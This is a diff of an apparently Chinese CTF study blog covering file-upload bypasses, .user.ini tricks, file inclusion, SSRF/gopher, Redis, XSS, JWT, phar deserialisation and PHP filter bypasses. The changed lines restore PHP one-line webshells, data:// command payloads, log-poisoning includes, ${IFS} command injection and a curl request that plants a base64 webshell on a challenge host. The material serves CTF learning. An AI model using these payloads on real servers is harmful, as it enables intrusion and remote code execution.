@@ -22,7 +22,7 @@
 <figure><img alt="&gt;.&lt;" loading="lazy" width="1156" height="958" src="/_astro/e82.jO-JZuBH_Z2efpe7.webp" /><figcaption>&gt;.&lt;</figcaption></figure>
 <figure><img alt="&gt;.&lt;" loading="lazy" width="1215" height="360" src="/_astro/e85.Bk1446oO_ZdhzDz.webp" /><figcaption>&gt;.&lt;</figcaption></figure><p></p></section>
 <section><h1>知识点（套路技巧+原理）<a href="#知识点套路技巧原理"><span>#</span></a></h1><section><h2>文件上传<a href="#文件上传"><span>#</span></a></h2><section><h3>比较简单的（Web151~152）<a href="#比较简单的web151152"><span>#</span></a></h3><p>上传符合题目要求的一句话木马文件（如图片、html等等）然后抓包上传行为改文件后缀为php。</p><blockquote><p><code>php</code>被过滤时可以采用大小写绕过。
-一句话木马结构为  或者 ，不要又忘了！！！</p></blockquote></section><section><h3>.user.ini的妙用原理（Web53~155）<a href="#userini的妙用原理web53155"><span>#</span></a></h3><p>.user.ini中两个中的配置就是<strong>auto_prepend_file</strong>和<strong>auto_append_file</strong>。这两个配置的意思就是：我们指定一个文件（如1.png），那么该文件就会被包含在要执行的php文件中（如index.php）.这两个设置的区别只是在于auto_prepend_file是在文件前插入，auto_append_file在文件最后插入。 只不过打安全在文件前插入用的更多。利用.user.ini的前提是服务器开启了CGI或者FastCGI，并且上传文件的存储路径下有index.php可执行文件。就是.user.ini可以把你指定的一个文件包含到这个目录下任意一个会以php执行的文件中（比如index.php、test.php），当访问index.php后这个被指定的文件，无论后缀是什么，都会以php的方式进行读取，所以可以绕过后端检测。
+一句话木马结构为 <code>&lt;?php @eval($_POST['cmd']); ?&gt;</code> 或者 <code>&lt;?php @eval($_GET['cmd']); ?&gt;</code>，不要又忘了！！！</p></blockquote></section><section><h3>.user.ini的妙用原理（Web53~155）<a href="#userini的妙用原理web53155"><span>#</span></a></h3><p>.user.ini中两个中的配置就是<strong>auto_prepend_file</strong>和<strong>auto_append_file</strong>。这两个配置的意思就是：我们指定一个文件（如1.png），那么该文件就会被包含在要执行的php文件中（如index.php）.这两个设置的区别只是在于auto_prepend_file是在文件前插入，auto_append_file在文件最后插入。 只不过打安全在文件前插入用的更多。利用.user.ini的前提是服务器开启了CGI或者FastCGI，并且上传文件的存储路径下有index.php可执行文件。就是.user.ini可以把你指定的一个文件包含到这个目录下任意一个会以php执行的文件中（比如index.php、test.php），当访问index.php后这个被指定的文件，无论后缀是什么，都会以php的方式进行读取，所以可以绕过后端检测。
 一般情况下这类题的解决流程：</p><ol>
 <li>先上传一个.user.ini文件</li>
 <li>再上传写入了一句话木马的图片马</li>
@@ -38,7 +38,7 @@
 <li>如果/upload/index.php在蚁剑里面连接返回为空的话就直接连/upload</li>
 <li>当<code>[]</code>被过滤的时候可以用花括号<code>{}</code>绕过 （Web156）</li>
 <li>当 <code>[]</code> <code>{}</code> <code>;</code> <code>()</code> 都被过滤的时候可以直接采用命令执行，类似 <code>&lt;?=</code>tac ../f*<code>?&gt;</code>  （Web157~159）</li>
-<li>如果在上一点的基础上还过滤了空格、反引号 <strong>`</strong> 以及log字符串的话，显然日志路径 /var/log/没法用了，所以这里采用日志包含注入，include包含文件加上字符串拼接log。就像这样：  ，没有过滤双引号可以用 <strong>.</strong> 分隔开log，PHP 解析时会自己拼接成完整的路径从而达到绕过的目的。另外，Nginx 的访问日志会记录每个请求的 User-Agent 头。所以可以将恶意 PHP 代码写入 User-Agent，这样代码就会被记录到日志文件中。（日志投毒） （Web160）</li>
+<li>如果在上一点的基础上还过滤了空格、反引号 <strong>`</strong> 以及log字符串的话，显然日志路径 /var/log/没法用了，所以这里采用日志包含注入，include包含文件加上字符串拼接log。就像这样： <code>&lt;?=include"/var/lo"."g/nginx/access.lo"."g"?&gt;</code> ，没有过滤双引号可以用 <strong>.</strong> 分隔开log，PHP 解析时会自己拼接成完整的路径从而达到绕过的目的。另外，Nginx 的访问日志会记录每个请求的 User-Agent 头。所以可以将恶意 PHP 代码写入 User-Agent，这样代码就会被记录到日志文件中。（日志投毒） （Web160）</li>
 <li>如果题目要求的格式是图片并且有文件头校验的话，就可以在刚刚的两份文件也就是.user.ini文件和新建的那个png文件的最开始都带上 <code>GIF89a</code> （最好换行跟正文内容隔开哦）（Web161）</li>
 </ul><p>以上这几种解决方法的流程大概就是这样子：</p><ol>
 <li>先上传一个.user.ini文件</li>
@@ -46,16 +46,16 @@
 <li>上传刚刚新建的文件</li>
 <li>Sign题目网页访问/upload/index.php (对了，如果是日志注入的话得抓包这个行为然后在BP里面改了之后再放行)
 <strong>注</strong>：.user.ini文件里的内容必须要和新建的文件的名字相符合！！文件名得是一样的才行！！！</li>
-</ol></section><section><h3>php短标签（Web155）<a href="#php短标签web155"><span>#</span></a></h3><p>一则WP里面讲的非常详细<em>web155和web154的区别在于upload.php对于字符检测所使用的函数不同 两段代码的主要差异在于检查文件内容是否包含“php”字符串时使用的函数： 154代码使用 strrpos(<span><span>content,"php")==FALSE：strrpos查找字符串中“php”最后一次出现的位置（区分大小写），返回位置索引或FALSE。如果文件内容中包含“php”（如&lt;?php），strrpos返回非FALSE，导致上传失败，返回错误代码code=&gt;3和消息“文件内容不合规”。155代码使用stripos(content, "php") == FALSE： strrpos 查找字符串中“php”最后一次出现的位置（区分大小写），返回位置索引或 FALSE。 如果文件内容中包含“php”（如 &lt;?php），strrpos 返回非 FALSE，导致上传失败，返回错误代码 code=&gt;3 和消息“文件内容不合规”。 155代码使用 stripos(</span><span><span><span></span><span>co</span><span>n</span><span>t</span><span>e</span><span>n</span><span>t</span><span>,</span><span></span><span>"</span><span>p</span><span>h</span><span>p</span><span>"</span><span>)</span><span></span><span>==</span><span></span></span><span><span></span><span>F</span><span>A</span><span>L</span><span>S</span><span>E</span><span>：</span><span>s</span><span>t</span><span>r</span><span>r</span><span>p</span><span>os</span><span>查找字符串中</span><span>“</span><span>p</span><span>h</span><span>p</span><span>”</span><span>最后一次出现的位置（区分大小写），返回位置索引或</span><span>F</span><span>A</span><span>L</span><span>S</span><span>E</span><span>。如果文件内容中包含</span><span>“</span><span>p</span><span>h</span><span>p</span><span>”</span><span>（如</span><span></span><span>&lt;</span></span><span><span></span><span>?</span><span>p</span><span>h</span><span>p</span><span>），</span><span>s</span><span>t</span><span>r</span><span>r</span><span>p</span><span>os</span><span>返回非</span><span>F</span><span>A</span><span>L</span><span>S</span><span>E</span><span>，导致上传失败，返回错误代码</span><span>co</span><span>d</span><span>e</span><span></span><span>=&gt;</span><span></span></span><span><span></span><span>3</span><span>和消息</span><span>“</span><span>文件内容不合规</span><span>”</span><span>。</span><span>155</span><span>代码使用</span><span>s</span><span>t</span><span>r</span><span>i</span><span>p</span><span>os</span><span>(</span></span></span></span>content, “php”) === FALSE： stripos 类似 strrpos，但不区分大小写，查找“php”第一次出现的位置。 使用严格比较 === FALSE，检查是否完全没有找到“php”（如 PHP 或 php）。 如果文件内容包含“php”或“PHP”，上传失败，返回错误代码 code=&gt;2 和消息“文件类型不合规”</em></p><p>简单来说的话PHP短标签大概分为两类：<code>&lt;?=</code>和<code>&lt;? </code>,这两种的区别是前者更加泛用一点点，后者则需要条件<code>short_open_tag=On</code>才可以使用，前者则没有这个要求。</p></section></section><section><h2>文件包含<a href="#文件包含"><span>#</span></a></h2><section><h3>没有过滤时可以采用三种方法：<a href="#没有过滤时可以采用三种方法"><span>#</span></a></h3><ol>
+</ol></section><section><h3>php短标签（Web155）<a href="#php短标签web155"><span>#</span></a></h3><p>一则WP里面讲的非常详细<em>web155和web154的区别在于upload.php对于字符检测所使用的函数不同 两段代码的主要差异在于检查文件内容是否包含“php”字符串时使用的函数： 154代码使用 strrpos($content, “php”) == FALSE： strrpos 查找字符串中“php”最后一次出现的位置（区分大小写），返回位置索引或 FALSE。 如果文件内容中包含“php”（如 <code>&lt;?php</code>），strrpos 返回非 FALSE，导致上传失败，返回错误代码 code=&gt;3 和消息“文件内容不合规”。 155代码使用 stripos($content, “php”) === FALSE： stripos 类似 strrpos，但不区分大小写，查找“php”第一次出现的位置。 使用严格比较 === FALSE，检查是否完全没有找到“php”（如 PHP 或 php）。 如果文件内容包含“php”或“PHP”，上传失败，返回错误代码 code=&gt;2 和消息“文件类型不合规”</em></p><p>简单来说的话PHP短标签大概分为两类：<code>&lt;?=</code>和<code>&lt;? </code>,这两种的区别是前者更加泛用一点点，后者则需要条件<code>short_open_tag=On</code>才可以使用，前者则没有这个要求。</p></section></section><section><h2>文件包含<a href="#文件包含"><span>#</span></a></h2><section><h3>没有过滤时可以采用三种方法：<a href="#没有过滤时可以采用三种方法"><span>#</span></a></h3><ol>
 <li>
 <p><strong>日志包含</strong>
 &gt;?file=../../../../var/log/nginx/access.log
-&gt;</p>
+&gt;<code>&lt;?php eval($_POST[a]); ?&gt;</code></p>
 </li>
 <li>
 <p><strong>data伪协议</strong>
-&gt;?file=data://text/plain,
-&gt;?file=data://text/plain,</p>
+&gt;?file=data://text/plain,<code>&lt;?php system("ls")?&gt;</code>
+&gt;?file=data://text/plain,<code>&lt;?php system("tac flag.php")?&gt;</code></p>
 </li>
 <li>
 <p><strong>fliter伪协议</strong>(最好是知道flag在哪个位置的时候用)
@@ -207,7 +207,7 @@ OK拿到了一份账密,返回主页登一下。
 端口（Port）是计算机网络中的一个逻辑概念，用于标识计算机上运行的不同网络应用程序或服务。它是一个16位的数字编号，范围是0 - 65535。
 端口的主要作用是让操作系统能够区分同一台计算机上运行的不同网络应用程序。例如，在浏览器中访问网页时，浏览器会通过网络与服务器通信，而端口就是用来区分这个通信是属于浏览器的，还是属于其他应用程序的。
 简单来说，端口就是“主机上某个服务的门牌号”。IP 定位到一台主机，端口定位到这台主机上的某个服务/进程。
-详细可看<a href="https://blog.csdn.net/m0_67906358/article/details/147711743?ops_request_misc=&amp;request_id=&amp;biz_id=102&amp;utm_term=%E7%AB%AF%E5%8F%A3&amp;utm_medium=distribute.pc_search_result.none-task-blog-2~all~sobaiduweb~default-0-147711743.142%5Ev102%5Epc_search_result_base2&amp;spm=1018.2226.3001.4187%E3%80%82" target="_blank">https://blog.csdn.net/m0_67906358/article/details/147711743?ops_request_misc=&amp;request_id=&amp;biz_id=102&amp;utm_term=%E7%AB%AF%E5%8F%A3&amp;utm_medium=distribute.pc_search_result.none-task-blog-2~all~sobaiduweb~default-0-147711743.142^v102^pc_search_result_base2&amp;spm=1018.2226.3001.4187。</a>
+详细可看<a href="https://blog.csdn.net/m0_67906358/article/details/147711743?ops_request_misc=&amp;request_id=&amp;biz_id=102&amp;utm_term=%E7%AB%AF%E5%8F%A3&amp;utm_medium=distribute.pc_search_result.none-task-blog-2%5C~all%5C~sobaiduweb%5C~default-0-147711743.142%5Ev102%5Epc_search_result_base2&amp;spm=1018.2226.3001.4187%E3%80%82" target="_blank">https://blog.csdn.net/m0_67906358/article/details/147711743?ops_request_misc=&amp;request_id=&amp;biz_id=102&amp;utm_term=%E7%AB%AF%E5%8F%A3&amp;utm_medium=distribute.pc_search_result.none-task-blog-2\~all\~sobaiduweb\~default-0-147711743.142^v102^pc_search_result_base2&amp;spm=1018.2226.3001.4187。</a>
 在ctf中，端口一般有这些用途</p><ol>
 <li>
 <p>信息收集/服务发现
@@ -254,7 +254,7 @@ Gopher协议格式为<code>URL:gopher://&lt;host&gt;:&lt;port&gt;/&lt;gopher-pat
 <li>gopher的默认端口是70</li>
 <li>如果发起post请求,回车换行需要使用%0d%0,如果多个参数,参数之间的&amp;也需要进行URL编码。</li>
 <li>gopher-path后需要加一个字符，防止tcp数据流改变，默认使用下划线_
-详细见<a href="https://blog.csdn.net/qq_60115503/article/details/124407499?ops_request_misc=elastic_search_misc&amp;request_id=c6cbf48e2d2efc8ea3831834843e1cdc&amp;biz_id=0&amp;utm_medium=distribute.pc_search_result.none-task-blog-2~all~top_positive~default-2-124407499-null-null.142%5Ev102%5Epc_search_result_base2&amp;utm_term=gopher&amp;spm=1018.2226.3001.4187%E3%80%82" target="_blank">https://blog.csdn.net/qq_60115503/article/details/124407499?ops_request_misc=elastic_search_misc&amp;request_id=c6cbf48e2d2efc8ea3831834843e1cdc&amp;biz_id=0&amp;utm_medium=distribute.pc_search_result.none-task-blog-2~all~top_positive~default-2-124407499-null-null.142^v102^pc_search_result_base2&amp;utm_term=gopher&amp;spm=1018.2226.3001.4187。</a></li>
+详细见<a href="https://blog.csdn.net/qq_60115503/article/details/124407499?ops_request_misc=elastic_search_misc&amp;request_id=c6cbf48e2d2efc8ea3831834843e1cdc&amp;biz_id=0&amp;utm_medium=distribute.pc_search_result.none-task-blog-2%5C~all%5C~top_positive%5C~default-2-124407499-null-null.142%5Ev102%5Epc_search_result_base2&amp;utm_term=gopher&amp;spm=1018.2226.3001.4187%E3%80%82" target="_blank">https://blog.csdn.net/qq_60115503/article/details/124407499?ops_request_misc=elastic_search_misc&amp;request_id=c6cbf48e2d2efc8ea3831834843e1cdc&amp;biz_id=0&amp;utm_medium=distribute.pc_search_result.none-task-blog-2\~all\~top_positive\~default-2-124407499-null-null.142^v102^pc_search_result_base2&amp;utm_term=gopher&amp;spm=1018.2226.3001.4187。</a></li>
 </ul></section><section><h2>SSRF<a href="#ssrf"><span>#</span></a></h2><ol>
 <li><strong>什么是SSRF</strong>
 SSRF是Server Side Request  Forgery的缩写，是一种安全漏洞和攻击技术，指攻击者能够从易受攻击的Web应用程序发送精心设计的请求对其他网络进行攻击。一般情况下，SSRF攻击的目标是从外网无法访问的内部系统。把一个可以发起网络请求的服务当作跳板来攻击其他服务。
@@ -266,7 +266,7 @@ SSRF是Server Side Request  Forgery的缩写，是一种安全漏洞和攻击技
 <li>目标服务器收到请求并解析URL。</li>
 <li>目标服务器发起请求到注入的URL。</li>
 <li>攻击者通过构造特定的URL，利用目标服务器上的漏洞来访问内部网络、敏感文件或执行远程代码。
-其他相关内容详见<a href="https://blog.csdn.net/qq_63594215/article/details/137275594?ops_request_misc=elastic_search_misc&amp;request_id=70e0bf6af37e0b396d46757e5a0ab5e4&amp;biz_id=0&amp;utm_medium=distribute.pc_search_result.none-task-blog-2~all~ElasticCommercialInsert~search_v2-1-137275594-null-null.142%5Ev102%5Epc_search_result_base2&amp;utm_term=SSRF&amp;spm=1018.2226.3001.4187%E3%80%82" target="_blank">https://blog.csdn.net/qq_63594215/article/details/137275594?ops_request_misc=elastic_search_misc&amp;request_id=70e0bf6af37e0b396d46757e5a0ab5e4&amp;biz_id=0&amp;utm_medium=distribute.pc_search_result.none-task-blog-2~all~ElasticCommercialInsert~search_v2-1-137275594-null-null.142^v102^pc_search_result_base2&amp;utm_term=SSRF&amp;spm=1018.2226.3001.4187。</a></li>
+其他相关内容详见<a href="https://blog.csdn.net/qq_63594215/article/details/137275594?ops_request_misc=elastic_search_misc&amp;request_id=70e0bf6af37e0b396d46757e5a0ab5e4&amp;biz_id=0&amp;utm_medium=distribute.pc_search_result.none-task-blog-2%5C~all%5C~ElasticCommercialInsert%5C~search_v2-1-137275594-null-null.142%5Ev102%5Epc_search_result_base2&amp;utm_term=SSRF&amp;spm=1018.2226.3001.4187%E3%80%82" target="_blank">https://blog.csdn.net/qq_63594215/article/details/137275594?ops_request_misc=elastic_search_misc&amp;request_id=70e0bf6af37e0b396d46757e5a0ab5e4&amp;biz_id=0&amp;utm_medium=distribute.pc_search_result.none-task-blog-2\~all\~ElasticCommercialInsert\~search_v2-1-137275594-null-null.142^v102^pc_search_result_base2&amp;utm_term=SSRF&amp;spm=1018.2226.3001.4187。</a></li>
 </ul></section><section><h2>Redis 协议<a href="#redis-协议"><span>#</span></a></h2><p>当我们谈论Redis时，一般来说，我们讨论的核心是它用来存储和检索数据的多种数据结构：字符串、列表（Lists）、集合（Sets）、有序集合（Sorted Sets）和散列表（Hashes）等。但是，这些操作必须通过一定的协议来执行，这个协议就是Redis协议 (RESP, Redis Serialization Protocol)。RESP 是一个简单而强大的协议，设计得非常易于理解和实现，几乎可以说是目前中间件中最简单的一种协议。
 Redis协议，也被称为 RESP (Redis Serialization Protocol)，它是一种简单的文本协议，用于在客户端和服务器之间操作和传输数据。可以说是最简单的一种传输协议。
 RESP 协议描述了不同类型的数据结构 ，并且定义了请求和响应之间如何以这些数据结构进行交互。</p><ol>
@@ -275,7 +275,7 @@ RESP 协议描述了不同类型的数据结构 ，并且定义了请求和响�
 <li>简单字符串（Simple Strings）: 以 “+” 开头，例如 “+OK\r\n” 表示一个成功的响应。</li>
 <li>错误（Errors）: 以 “-” 开头，例如 “-ERR unknown command\r\n” 表示一个错误响应。</li>
 <li>整数（Integers）: 以 “:” 开头，例如 “&lt;1000&gt;\r\n” 表示整数1000。</li>
-<li>批量字符串（Bulk Strings）: 以 “<span><span>”开头，例如“” 开头，例如 “</span><span><span><span></span><span>”</span><span>开头，例如</span><span>“</span></span></span></span>6\r\nfoobar\r\n” 表示一个长度为6的字符串 “foobar”。</li>
+<li>批量字符串（Bulk Strings）: 以 “$” 开头，例如 “$6\r\nfoobar\r\n” 表示一个长度为6的字符串 “foobar”。</li>
 <li>数组（Arrays）: 以 “*” 开头，例如 “*3\r\n&lt;1&gt;\r\n&lt;2&gt;\r\n&lt;3&gt;\r\n” 表示包含3个整数的数组 [1, 2, 3]。
 RESP 非常简单且人类可读，这使得 Redis 能够易于使用和调试。同时，RESP 也允许客户端和服务器以高效和低延迟的方式发送和接收数据。在RESP协议中，客户端向服务器发送命令请求，服务器接收并处理这些命令，然后返回一个响应。服务器能够一次处理多个命令，并且能够处理各种类型的数据，包括字符串 、列表、集合、散列表等。</li>
 </ul><ol>
@@ -283,7 +283,7 @@ RESP 非常简单且人类可读，这使得 Redis 能够易于使用和调试�
 请求和响应之间的交互模式
 <strong>RESP协议的数据传输采用简单的文本流，使用\r\n进行分隔符。</strong>（<code>\r\n</code>是回车换行，Redis必须用这个结尾）
 此外，RESP协议还定义了请求和响应之间的交互模式。在大多数情况下，交互模式是请求/响应模式，即客户端发送一个请求，然后服务器返回一个响应。然而，RESP协议也支持服务器推送模式（push messages），在这种模式下，服务器可以在没有接收到请求的情况下向客户端发送消息。这对于实现实时通信和事件驱动的应用场景非常有用。
-详细看这个：<a href="https://blog.csdn.net/wangshuai6707/article/details/132742584?ops_request_misc=&amp;request_id=&amp;biz_id=102&amp;utm_term=Redis%20%E5%8D%8F%E8%AE%AE&amp;utm_medium=distribute.pc_search_result.none-task-blog-2~all~sobaiduweb~default-0-132742584.142%5Ev102%5Epc_search_result_base2&amp;spm=1018.2226.3001.4187%E3%80%82" target="_blank">https://blog.csdn.net/wangshuai6707/article/details/132742584?ops_request_misc=&amp;request_id=&amp;biz_id=102&amp;utm_term=Redis%20%E5%8D%8F%E8%AE%AE&amp;utm_medium=distribute.pc_search_result.none-task-blog-2~all~sobaiduweb~default-0-132742584.142^v102^pc_search_result_base2&amp;spm=1018.2226.3001.4187。</a></li>
+详细看这个：<a href="https://blog.csdn.net/wangshuai6707/article/details/132742584?ops_request_misc=&amp;request_id=&amp;biz_id=102&amp;utm_term=Redis%20%E5%8D%8F%E8%AE%AE&amp;utm_medium=distribute.pc_search_result.none-task-blog-2%5C~all%5C~sobaiduweb%5C~default-0-132742584.142%5Ev102%5Epc_search_result_base2&amp;spm=1018.2226.3001.4187%E3%80%82" target="_blank">https://blog.csdn.net/wangshuai6707/article/details/132742584?ops_request_misc=&amp;request_id=&amp;biz_id=102&amp;utm_term=Redis%20%E5%8D%8F%E8%AE%AE&amp;utm_medium=distribute.pc_search_result.none-task-blog-2\~all\~sobaiduweb\~default-0-132742584.142^v102^pc_search_result_base2&amp;spm=1018.2226.3001.4187。</a></li>
 </ol></section><section><h2>XXS（跨站脚本攻击）<a href="#xxs跨站脚本攻击"><span>#</span></a></h2><p>XSS 攻击通常指的是通过利用网页开发时留下的漏洞，通过巧妙的方法注入恶意指令代码到网页，使用户加载并执行攻击者恶意制造的网页程序。这些恶意网页程序通常是JavaScript，但实际上也可以包括Java、 VBScript、ActiveX、 Flash 或者甚至是普通的HTML。攻击成功后，攻击者可能得到包括但不限于更高的权限（如执行一些操作）、私密网页内容、会话和cookie等各种内容</p><ul>
 <li><strong>常见的xss分类</strong></li>
 </ul><ol>
@@ -298,7 +298,7 @@ RESP 非常简单且人类可读，这使得 Redis 能够易于使用和调试�
 <li>
 <p><strong>储存型</strong>
 当攻击者发现有存储 型xss漏洞时，攻击者将恶意的跨站注入脚本写入网站的数据库中，当有人再次访问这个网页的时候就会触存储型xss，进而进行xss攻击。
-详细请看：<a href="https://blog.csdn.net/m0_66458291/article/details/135127390?ops_request_misc=elastic_search_misc&amp;request_id=5411d4d552f5206ba8e98102cef654af&amp;biz_id=0&amp;utm_medium=distribute.pc_search_result.none-task-blog-2~all~top_positive~default-2-135127390-null-null.142%5Ev102%5Epc_search_result_base2&amp;utm_term=xxs&amp;spm=1018.2226.3001.4187%E3%80%82" target="_blank">https://blog.csdn.net/m0_66458291/article/details/135127390?ops_request_misc=elastic_search_misc&amp;request_id=5411d4d552f5206ba8e98102cef654af&amp;biz_id=0&amp;utm_medium=distribute.pc_search_result.none-task-blog-2~all~top_positive~default-2-135127390-null-null.142^v102^pc_search_result_base2&amp;utm_term=xxs&amp;spm=1018.2226.3001.4187。</a></p>
+详细请看：<a href="https://blog.csdn.net/m0_66458291/article/details/135127390?ops_request_misc=elastic_search_misc&amp;request_id=5411d4d552f5206ba8e98102cef654af&amp;biz_id=0&amp;utm_medium=distribute.pc_search_result.none-task-blog-2%5C~all%5C~top_positive%5C~default-2-135127390-null-null.142%5Ev102%5Epc_search_result_base2&amp;utm_term=xxs&amp;spm=1018.2226.3001.4187%E3%80%82" target="_blank">https://blog.csdn.net/m0_66458291/article/details/135127390?ops_request_misc=elastic_search_misc&amp;request_id=5411d4d552f5206ba8e98102cef654af&amp;biz_id=0&amp;utm_medium=distribute.pc_search_result.none-task-blog-2\~all\~top_positive\~default-2-135127390-null-null.142^v102^pc_search_result_base2&amp;utm_term=xxs&amp;spm=1018.2226.3001.4187。</a></p>
 </li>
 </ol></section><section><h2>JWT<a href="#jwt"><span>#</span></a></h2><p>JWT 就是一张<strong>服务器自己盖了章的通行证</strong>，长这样：</p><div><figure><figcaption></figcaption><pre><code><div><div><div>1</div></div><div><span>eyJhbGciOiJ... . eyJzdWIiOiJhZG1pbi... . NDzn5ZtVagMF...</span></div></div><div><div><div>2</div></div><div><span><span>    </span></span><span>第一段              第二段                第三段</span></div></div><div><div><div>3</div></div><div><span><span> </span></span><span>(用什么算法算的)    (通行证上写了谁)      (盖的章/签名)</span></div></div></code></pre><div><div></div><div></div></div></figure></div><p><strong>中间这段内容任何人都能解开看，也能随便改</strong>。它不是加密的，只是 base64 编码，跟明牌没区别。
 签票的时候，服务器做的事是：章 = 用 secret 这把”钥匙”，对“第一段.第二段”这串内容算一个哈希。访问 <code>/admin</code> 时先把输入的通行证拆开，拿第二段（role=xxx）
@@ -535,7 +535,7 @@ highlight_file() 是 PHP 内置的语法高亮函数。它的作用就是：读�
 </ol><ul>
 <li>把恶意phar伪装成GIF上传 ———— 上传脚本会把文件先写进 uploads/再校验，校验不过 → 文件在服务器停留0.5 秒 → 删除。</li>
 <li>趁这0.5秒，请求index.php?file=phar://uploads/xxx.gif/a.txt ———— file_get_contents 打开 phar:// → phar 扩展解析归档 → 反序列化 metadata。</li>
-<li>反序列化出 Cache 对象 → 脚本结束触发 __destruct → 调 $driver-&gt;save() ————  FileDriver::save() 执行 file_put_contents(‘shell.php’, '')。</li>
+<li>反序列化出 Cache 对象 → 脚本结束触发 __destruct → 调 $driver-&gt;save() ————  FileDriver::save() 执行 file_put_contents(‘shell.php’, ‘<code>&lt;?php ...?&gt;</code>’)。</li>
 <li>网站根目录出现 shell.php ———— 借 POP 链把一句话马写进网站根目录。</li>
 <li>读 /flag ———— 拿到flag。</li>
 </ul><ol>
@@ -561,7 +561,7 @@ highlight_file() 是 PHP 内置的语法高亮函数。它的作用就是：读�
 <li>在准备一份条件竞争的脚本（我这里是用AI生成的）并运行。</li>
 <li>马生成后是 shell.php，参数名是 0（因为 payload 写的是 $_GET[0]）。</li>
 <li>验证执行：在题目网址后加/shell.php?0=id，回显uid=33(www-data) gid=33(www-data)</li>
-<li>看根目录（加…/shell.php?0=ls<span><span>IFS−la{IFS}-la</span><span><span><span></span><span><span>I</span><span>F</span><span>S</span></span><span></span><span>−</span><span></span></span><span><span></span><span>l</span><span>a</span></span></span></span>{IFS}/）：
+<li>看根目录（加…/shell.php?0=ls${IFS}-la${IFS}/）：
 回显为<code>lrwxrwxrwx 1 root root 13 Oct 30 08:08 flag -&gt; /dev/shm/flag</code>
 发现 flag 是个软链</li>
 </ul><blockquote><p>动态环境把 flag 放在内存盘 /dev/shm，根目录只留个软链</p></blockquote><ul>
@@ -635,7 +635,7 @@ phar://
 <p><strong>取反是什么?</strong>
 在计算机中，所有的字符（字母、数字、符号）本质上都是一串二进制数字（0 和 1）。“按位取反”就是把所有的 0 变成 1，所有的 1 变成 0。在传输时，若将字母或字符串进行十六进制转换，这时候得到的是不可见字符，我们在浏览器的 URL 里是没法直接打出这个字符的。</p>
 </li>
-</ul><blockquote><p>拿s举例：字母 s 的 ASCII 码是 115。转换成 8 位二进制是：0111 0011。我们对它进行取反（）操作：0 变 1，1 变 0。结果变成：1000 1100。这个二进制 1000 1100 转换成十六进制是 0x8C 。而在 URL 中，不可见字符用 % 加上十六进制表示。所以，0x8C 在 URL 里写成 %8C。另： PHP 接收参数时的顺序:（1）浏览器发送请求：?cmd=(%8C);（2）PHP 接收到底层数据，自动进行一次 URL 解码。%8C 被还原成了真正的不可见字符 \x8C。（3）此时，变量 <span>code 的值实际上是：(~&lt;不可见字符&gt;)。（4）正则检查开始：preg_match("/[a-z0-9_'\"\s]/i", </span>code)。正则引擎看到的是一堆 ~ 和括号，以及一个不可见字符。它不知道这个不可见字符是什么，只知道它不在拦截黑名单里！完美绕过！（5）执行 eval($code)：PHP 开始执行代码。它看到 ~ 符号，于是对那个不可见字符进行取反，瞬间就把它变成了字母 s。</p></blockquote><ul>
+</ul><blockquote><p>拿s举例：字母 s 的 ASCII 码是 115。转换成 8 位二进制是：0111 0011。我们对它进行取反（~）操作：0 变 1，1 变 0。结果变成：1000 1100。这个二进制 1000 1100 转换成十六进制是 0x8C 。而在 URL 中，不可见字符用 % 加上十六进制表示。所以，0x8C 在 URL 里写成 %8C。另： PHP 接收参数时的顺序:（1）浏览器发送请求：?cmd=(~%8C);（2）PHP 接收到底层数据，自动进行一次 URL 解码。%8C 被还原成了真正的不可见字符 \x8C。（3）此时，变量 $code 的值实际上是：(~&lt;不可见字符&gt;)。（4）正则检查开始：preg_match(”/[a-z0-9_’“\s]/i”, $code)。正则引擎看到的是一堆 ~ 和括号，以及一个不可见字符。它不知道这个不可见字符是什么，只知道它不在拦截黑名单里！完美绕过！（5）执行 eval($code)：PHP 开始执行代码。它看到 ~ 符号，于是对那个不可见字符进行取反，瞬间就把它变成了字母 s。</p></blockquote><ul>
 <li><strong>为什么不直接对<code>system("cat&lt;/flag")</code>取反？</strong>
 在 PHP 中，取反操作符 ~ 的优先级比较高。如果你直接写 <code>~%8C%86%8C%8B%9A%92</code>，PHP 会把它当作一个整体取反，变成一个不可见字符串。但我们需要的是执行<code>system</code>这个函数。所以，必须先让取反操作执行完毕，得到一个字符串 “system”，然后再把它当成函数名去调用。</li>
 </ul><ol>
@@ -725,7 +725,7 @@ phar://
 <li>接下来打开powershell用curl写一句话木马：
 curl.exe “<a href="http://80-ba070d89-59b2-4cfd-b6d9-ddf7369ec478.challenge.ctfplus.cn/death.php?filename=php://filter/convert.base64-decode/resource=shell.php" target="_blank">http://80-ba070d89-59b2-4cfd-b6d9-ddf7369ec478.challenge.ctfplus.cn/death.php?filename=php://filter/convert.base64-decode/resource=shell.php</a>” -H “Cookie: PHPSESSID=d7b4688ec35905908641821deb57ac79” —data-urlencode “content=aPD9waHAgQGV2YWwoJF9QT1NUWzFdKTs/Pg==”</li>
 </ol><p>因为有：</p><div><figure><figcaption></figcaption><pre><code><div><div><div>1</div></div><div><span>if (empty($_SESSION[</span><span>'ezphp_level1'</span><span>])) {</span></div></div><div><div><div>2</div></div><div><span><span>    </span></span><span>http_response_code(404)</span><span>;</span></div></div><div><div><div>3</div></div><div><span><span>    </span></span><span>exit(</span><span>"not found"</span><span>)</span><span>;</span></div></div><div><div><div>4</div></div><div><span>}</span></div></div></code></pre><div><div></div><div></div></div></figure></div><p><strong>注</strong>：PHP 的 session 靠请求头里的 <code>Cookie: PHPSESSID=xxx</code> 把请求和第一关的会话文件绑定起来。curl 默认不带浏览器的cookie，所以必须用 <code>-H</code> 手动塞一个请求头进去；不带的话服务器认不出你过了第一关，直接返回 <code>not found</code>。</p><div><figure><figcaption></figcaption><pre><code><div><div><div>1</div></div><div><span>$</span><span>content</span><span><span> </span><span>=</span><span> $_POST[</span></span><span>'content'</span><span>]</span><span>;</span></div></div></code></pre><div><div></div><div></div></div></figure></div><p>这个说明POST参数需要来自请求体，而不是在 URL 里，所以要在curl 里用 <code>--data-urlencode</code>来表示 “用 POST 方式发数据到 body”。</p><p>因为有这个：</p><div><figure><figcaption></figcaption><pre><code><div><div><div>1</div></div><div><span>&lt;?php exit</span><span>;?&gt;  +  content</span></div></div></code></pre><div><div></div><div></div></div></figure></div><ol>
